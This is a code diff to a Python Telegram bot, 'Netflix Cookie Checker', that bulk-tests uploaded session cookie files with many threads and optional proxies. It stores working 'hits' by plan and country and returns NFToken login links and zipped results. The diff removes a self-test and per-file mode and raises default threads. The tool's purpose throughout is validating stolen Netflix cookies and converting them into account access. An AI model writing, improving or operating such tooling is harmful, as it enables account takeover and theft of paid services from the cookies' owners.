@@ -3089,15 +3089,10 @@ def main():
 # ======================================================================
 load_dotenv()
 
-UA = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-    "AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
-)
-
 BOT_TOKEN = os.getenv("BOT_TOKEN", "").strip()
 _raw_admins = os.getenv("ALLOWED_USER_IDS", "").strip()
 ALLOWED_USER_IDS = {int(x) for x in re.findall(r"-?\d+", _raw_admins)}
-THREADS = max(1, min(300, int(os.getenv("THREADS", "10") or 10)))
+THREADS = max(1, min(300, int(os.getenv("THREADS", "30") or 30)))
 MAX_UPLOAD_MB = int(os.getenv("MAX_UPLOAD_MB", "20") or 20)
 MAX_UNZIP_MB = int(os.getenv("MAX_UNZIP_MB", "200") or 200)
 MAX_ARCHIVE_FILES = int(os.getenv("MAX_ARCHIVE_FILES", "3000") or 3000)
@@ -3106,7 +3101,6 @@ MAX_HIT_FILES = int(os.getenv("MAX_HIT_FILES", "8") or 8)
 JOB_TTL_HOURS = float(os.getenv("JOB_TTL_HOURS", "6") or 6)
 DISPLAY_MODE = os.getenv("DISPLAY_MODE", "log").strip().lower()
 NFT_MODE = os.getenv("NFTOKEN_MODE", "both").strip().lower()
-PROXY_MODE = os.getenv("PROXY_MODE", "off").strip().lower()
 JOBS_DIR = os.getenv("JOBS_DIR", "jobs").strip() or "jobs"
 STORE_DIR = os.getenv("STORE_DIR", "store").strip() or "store"
 HITS_PAGE_SIZE = max(3, min(20, int(os.getenv("HITS_PAGE_SIZE", "8") or 8)))
@@ -3122,7 +3116,6 @@ COMMANDS = [
     ("start", "Welcome message"),
     ("help", "How to use this bot"),
     ("hits", "Browse stored hits by plan or country"),
-    ("selftest", "Check egress IP and Netflix reachability"),
     ("status", "Queue and job status"),
     ("cancel", "Drop your queued job"),
     ("id", "Show your Telegram user ID"),
@@ -3260,17 +3253,17 @@ def slugify(value: str, fallback: str = "unknown") -> str:
     return cleaned[:60] or fallback
 
 
-def find_dirs(root: str, prefix: str):
-    for cur, dirs, _files in os.walk(root):
-        for name in dirs:
-            if name.startswith(prefix):
-                yield os.path.join(cur, name)
-
-
 def ingest_hits(job_dir: str, job_id: str, user_id: int) -> int:
     """Copy every produced hit into the store and index it. Returns count."""
+    results_root = os.path.join(job_dir, "Results")
+    if not os.path.isdir(results_root):
+        return 0
+
     stored = 0
-    for method_dir in find_dirs(job_dir, "Cookies_Method_"):
+    for entry in os.listdir(results_root):
+        if not entry.startswith("Cookies_Method_"):
+            continue
+        method_dir = os.path.join(results_root, entry)
         for cur, _dirs, files in os.walk(method_dir):
             plan = os.path.relpath(cur, method_dir)
             if plan in (".", ""):
@@ -3282,7 +3275,8 @@ def ingest_hits(job_dir: str, job_id: str, user_id: int) -> int:
                 stem = os.path.splitext(name)[0]
                 country_raw, _, email = stem.partition("_")
                 country = (country_raw or "Unknown").strip() or "Unknown"
-                country_dir = os.path.join(STORE_DIR, slugify(plan), slugify(country))
+                plan_dir = os.path.join(STORE_DIR, slugify(plan))
+                country_dir = os.path.join(plan_dir, slugify(country))
                 os.makedirs(country_dir, exist_ok=True)
                 fname = f"{uuid.uuid4().hex[:10]}_{slugify(name, 'hit.txt')}"
                 dest = os.path.join(country_dir, fname)
@@ -3421,14 +3415,6 @@ def build_config(chat_id: int) -> dict:
     return cfg
 
 
-def direct_marker(job_dir: str) -> None:
-    """A comment-only proxy.txt keeps load_proxies() empty for the whole job."""
-    path = os.path.join(job_dir, "proxy.txt")
-    if not os.path.exists(path):
-        with open(path, "w", encoding="utf-8") as fh:
-            fh.write("# direct mode - no proxy\n")
-
-
 # ----------------------------------------------------------------------
 # Job runner
 # ----------------------------------------------------------------------
@@ -3436,11 +3422,9 @@ def run_job(job: dict) -> None:
     job_id = job["id"]
     chat_id = job["chat_id"]
     user_id = job["user_id"]
-    job_dir = os.path.abspath(os.path.join(JOBS_DIR, job_id))
+    job_dir = os.path.join(JOBS_DIR, job_id)
     raw_dir = os.path.join(job_dir, "raw")
     input_dir = os.path.join(job_dir, "input")
-    results_root = os.path.join(job_dir, "Results")
-    per_file_root = os.path.join(results_root, "per_file")
     os.makedirs(input_dir, exist_ok=True)
 
     with JOBS_LOCK:
@@ -3487,60 +3471,34 @@ def run_job(job: dict) -> None:
             job["state"] = "failed"
             return
 
-        if PROXY_MODE == "off":
-            direct_marker(job_dir)
-        has_proxy = bool(load_proxies_at(job_dir))
+        has_proxy = os.path.exists(os.path.join(job_dir, "proxy.txt"))
         send_text(
             chat_id,
-            f"<b>{len(files)}</b> file(s) queued • {THREADS} threads • "
-            f"{'proxies' if has_proxy else 'direct (no proxy)'}\n"
-            "Checking one file at a time. Live hits arrive as they land.",
+            f"Checking <b>{len(files)}</b> file(s) • {THREADS} threads • "
+            f"proxies: {'yes' if has_proxy else 'no'}\n"
+            "Live hits arrive as they land.",
         )
 
-        os.makedirs(per_file_root, exist_ok=True)
         cwd = os.getcwd()
         os.chdir(job_dir)
         try:
-            for index, name in enumerate(files, start=1):
-                src = os.path.join(input_dir, name)
-                send_text(chat_id, f"[{index}/{len(files)}] checking <code>{esc(name)}</code>")
-                before = set(os.listdir(results_root)) if os.path.isdir(results_root) else set()
-                try:
-                    check_cookies(src, THREADS, build_config(chat_id))
-                except Exception as exc:
-                    log.exception("file %s crashed", name)
-                    send_text(chat_id, f"[{index}] error: <code>{esc(exc)}</code>")
-                after = set(os.listdir(results_root)) if os.path.isdir(results_root) else set()
-                created = [
-                    d for d in after - before
-                    if d.startswith("Cookies_Method_") or d.startswith("Active_Subscriptions_")
-                ]
-                slot = os.path.join(per_file_root, f"file_{index:03d}")
-                hits_this = 0
-                if created:
-                    os.makedirs(slot, exist_ok=True)
-                    for d in created:
-                        try:
-                            shutil.move(os.path.join(results_root, d), os.path.join(slot, d))
-                        except Exception:
-                            pass
-                    for cur, _d, fs in os.walk(slot):
-                        hits_this += sum(1 for f in fs if f.lower().endswith(".txt"))
-                if hits_this:
-                    send_text(chat_id, f"[{index}] <b>{hits_this}</b> hit(s)")
-                else:
-                    send_text(chat_id, f"[{index}] no hits")
+            check_cookies(input_dir, THREADS, build_config(chat_id))
         finally:
             os.chdir(cwd)
 
         stored = ingest_hits(job_dir, job_id, user_id)
 
+        results_root = os.path.join(job_dir, "Results")
+        listing = os.listdir(results_root) if os.path.isdir(results_root) else []
+        method_dirs = [os.path.join(results_root, d) for d in listing if d.startswith("Cookies_Method_")]
+
         buckets = {}
-        for cur, _d, fs in os.walk(per_file_root):
-            rel = os.path.relpath(cur, per_file_root)
-            for f in fs:
-                if f.lower().endswith(".txt"):
-                    buckets[rel] = buckets.get(rel, 0) + 1
+        for mdir in method_dirs:
+            for cur, _dirs, fs in os.walk(mdir):
+                label = os.path.relpath(cur, mdir)
+                for name in fs:
+                    if name.lower().endswith(".txt"):
+                        buckets[label] = buckets.get(label, 0) + 1
 
         failed_dir = os.path.join(job_dir, "failed")
         broken_dir = os.path.join(job_dir, "broken")
@@ -3560,13 +3518,13 @@ def run_job(job: dict) -> None:
             lines.append(f"• broken: <b>{broken_n}</b>")
         if stored:
             lines.append("")
-            lines.append(f"{stored} hit(s) stored — browse with /hits")
+            lines.append(f"{stored} hit(s) saved to the store — browse with /hits")
         send_text(chat_id, "\n".join(lines))
 
-        if os.path.isdir(per_file_root) and any(os.scandir(per_file_root)):
-            archive = os.path.join(job_dir, f"results_{int(time.time())}.zip")
-            zip_dir(per_file_root, archive)
-            send_document(chat_id, archive, caption="All results")
+        for mdir in method_dirs:
+            archive = os.path.join(job_dir, os.path.basename(mdir) + ".zip")
+            zip_dir(mdir, archive)
+            send_document(chat_id, archive, caption="All hits (by plan)")
 
         job["state"] = "done"
     except Exception as exc:
@@ -3580,19 +3538,6 @@ def run_job(job: dict) -> None:
                 os.remove(job["path"])
             except OSError:
                 pass
-
-
-def load_proxies_at(job_dir: str):
-    path = os.path.join(job_dir, "proxy.txt")
-    if not os.path.exists(path):
-        return []
-    out = []
-    with open(path, "r", encoding="utf-8", errors="ignore") as fh:
-        for line in fh:
-            proxy = _parse_proxy_line(line)
-            if proxy:
-                out.append(proxy)
-    return out
 
 
 def worker_loop() -> None:
@@ -3634,10 +3579,14 @@ async def cmd_start(update, _ctx) -> None:
         return
     await update.message.reply_text(
         "<b>Netflix Cookie Checker</b>\n\n"
-        "Send me a <code>.txt</code>, <code>.json</code> or <code>.zip</code>. "
-        "Archives are unpacked and every file is checked one at a time.\n\n"
-        "Hits stream live with NFToken links and are stored — browse with /hits.\n\n"
-        "/selftest checks the server's egress before you run anything.",
+        "Send me one of:\n"
+        "• a <code>.txt</code> cookie file\n"
+        "• a <code>.json</code> cookie export\n"
+        "• a <code>.zip</code> with any number of them (optionally including "
+        "<code>proxy.txt</code>)\n\n"
+        "Hits stream live with NFToken links and are kept on the server. "
+        "Browse them any time with /hits — by plan or by country.\n\n"
+        "/help for details.",
         parse_mode=ParseMode.HTML,
     )
 
@@ -3647,48 +3596,16 @@ async def cmd_help(update, _ctx) -> None:
         return
     await update.message.reply_text(
         "<b>Usage</b>\n"
-        "1. Send a cookie file or zip.\n"
-        "2. Files are checked sequentially, each one separately.\n"
-        "3. Hits arrive live and land in the store: /hits\n\n"
-        f"Mode: <b>{'direct, no proxy' if PROXY_MODE == 'off' else 'proxy from proxy.txt'}</b>\n"
-        f"Threads per file: <b>{THREADS}</b>\n"
-        f"Max upload: <b>{MAX_UPLOAD_MB} MB</b> • max unzipped: <b>{MAX_UNZIP_MB} MB</b>",
+        "1. Send a cookie file or zip archive.\n"
+        "2. Hits arrive live, each with NFToken login buttons.\n"
+        "3. Everything is stored — /hits lists it by plan or country.\n\n"
+        "Include a <code>proxy.txt</code> in the zip (any level) to route the "
+        "checks through proxies.\n\n"
+        f"Threads per job: <b>{THREADS}</b>\n"
+        f"Max upload: <b>{MAX_UPLOAD_MB} MB</b> • max unzipped: <b>{MAX_UNZIP_MB} MB</b>\n"
+        f"Queue limit: <b>{MAX_QUEUE}</b>",
         parse_mode=ParseMode.HTML,
     )
-
-
-async def cmd_selftest(update, _ctx) -> None:
-    if not authorized(update):
-        return
-    msg = await update.message.reply_text("Probing egress…")
-
-    def probe():
-        out = []
-        try:
-            ip = requests.get("https://api.ipify.org?format=json", timeout=12).json().get("ip")
-        except Exception as exc:
-            ip = f"error: {exc}"
-        out.append(f"egress ip: {ip}")
-        try:
-            geo = requests.get(
-                f"https://ipinfo.io/{ip}/json", timeout=12
-            ).json()
-            out.append(
-                f"region: {geo.get('country')} / {geo.get('region')} / {geo.get('city')}"
-            )
-        except Exception as exc:
-            out.append(f"region: error: {exc}")
-        for url in ("https://www.netflix.com/", "https://www.netflix.com/account/membership"):
-            try:
-                r = requests.get(url, timeout=20, headers={"User-Agent": UA}, allow_redirects=False)
-                out.append(f"{url.split('netflix.com')[-1] or '/'}: HTTP {r.status_code}, {len(r.text)} bytes")
-            except Exception as exc:
-                out.append(f"{url.split('netflix.com')[-1] or '/'}: error: {exc}")
-        return out
-
-    lines = await asyncio.to_thread(probe)
-    body = "\n".join(esc(line) for line in lines)
-    await msg.edit_text(f"<b>Selftest</b>\n<code>{body}</code>", parse_mode=ParseMode.HTML)
 
 
 async def cmd_status(update, _ctx) -> None:
@@ -3703,8 +3620,7 @@ async def cmd_status(update, _ctx) -> None:
     body = (
         f"Queue: <b>{queued}</b> waiting • <b>{running}</b> running\n"
         f"Your active jobs: <b>{len(mine)}</b>\n"
-        f"Stored hits: <b>{total['c'] if total else 0}</b>\n"
-        f"Mode: <b>{'direct' if PROXY_MODE == 'off' else 'proxy'}</b>"
+        f"Stored hits: <b>{total['c'] if total else 0}</b>"
     )
     if mine:
         body += "\n" + "\n".join(
@@ -3751,10 +3667,12 @@ def hits_menu() -> InlineKeyboardMarkup:
         rows.append([InlineKeyboardButton("── by plan ──", callback_data="h:noop")])
         for row in plans:
             rows.append(
-                [InlineKeyboardButton(
-                    f"{row['plan']} ({row['c']})",
-                    callback_data=f"h:l:p:0:{row['plan']}",
-                )]
+                [
+                    InlineKeyboardButton(
+                        f"{row['plan']} ({row['c']})",
+                        callback_data=f"h:l:p:0:{row['plan']}",
+                    )
+                ]
             )
     countries = db_all("SELECT country, COUNT(*) c FROM hits GROUP BY country ORDER BY c DESC LIMIT 10")
     if countries:
@@ -3762,10 +3680,12 @@ def hits_menu() -> InlineKeyboardMarkup:
         for row in countries:
             flag = country_code_to_flag(row["country"]) or "🌐"
             rows.append(
-                [InlineKeyboardButton(
-                    f"{flag} {row['country']} ({row['c']})",
-                    callback_data=f"h:l:c:0:{row['country']}",
-                )]
+                [
+                    InlineKeyboardButton(
+                        f"{flag} {row['country']} ({row['c']})",
+                        callback_data=f"h:l:c:0:{row['country']}",
+                    )
+                ]
             )
     rows.append([InlineKeyboardButton("🕒 Latest", callback_data="h:l:a:0:-")])
     if total:
@@ -3933,7 +3853,7 @@ async def on_document(update, ctx) -> None:
         return
 
     job_id = uuid.uuid4().hex
-    job_dir = os.path.abspath(os.path.join(JOBS_DIR, job_id))
+    job_dir = os.path.join(JOBS_DIR, job_id)
     os.makedirs(job_dir, exist_ok=True)
     dest = os.path.join(job_dir, re.sub(r"[^\w.\-]+", "_", name))
 
@@ -3974,7 +3894,7 @@ async def post_init(app) -> None:
 
     await app.bot.set_my_commands([BotCommand(c, d) for c, d in COMMANDS])
     me = await app.bot.get_me()
-    log.info("authorised as @%s (id=%s) — proxy mode=%s", me.username, me.id, PROXY_MODE)
+    log.info("authorised as @%s (id=%s)", me.username, me.id)
 
     if not WORKER_STARTED:
         WORKER = threading.Thread(target=worker_loop, name="nf-worker", daemon=True)
@@ -3998,7 +3918,6 @@ def start_health_server() -> None:
                         "queue": JOB_QUEUE.qsize(),
                         "jobs": len(JOBS),
                         "stored_hits": total["c"] if total else 0,
-                        "proxy_mode": PROXY_MODE,
                         "worker_alive": bool(WORKER and WORKER.is_alive()),
                     }
                 ).encode()
@@ -4062,7 +3981,6 @@ def build_app():
     app.add_handler(CommandHandler("start", cmd_start))
     app.add_handler(CommandHandler("help", cmd_help))
     app.add_handler(CommandHandler("hits", cmd_hits))
-    app.add_handler(CommandHandler("selftest", cmd_selftest))
     app.add_handler(CommandHandler("status", cmd_status))
     app.add_handler(CommandHandler("cancel", cmd_cancel))
     app.add_handler(CommandHandler("id", cmd_id))
@@ -4073,11 +3991,7 @@ def build_app():
 
 
 def bot_main() -> None:
-    log.info(
-        "boot: python=%s cwd=%s threads=%s store=%s proxy=%s tz=%s",
-        sys.version.split()[0], os.getcwd(), THREADS, STORE_DIR, PROXY_MODE,
-        os.environ.get("TZ", "unset"),
-    )
+    log.info("boot: python=%s cwd=%s threads=%s store=%s", sys.version.split()[0], os.getcwd(), THREADS, STORE_DIR)
     preflight()
     if not ALLOWED_USER_IDS:
         log.warning("ALLOWED_USER_IDS empty — bot is open to everyone")
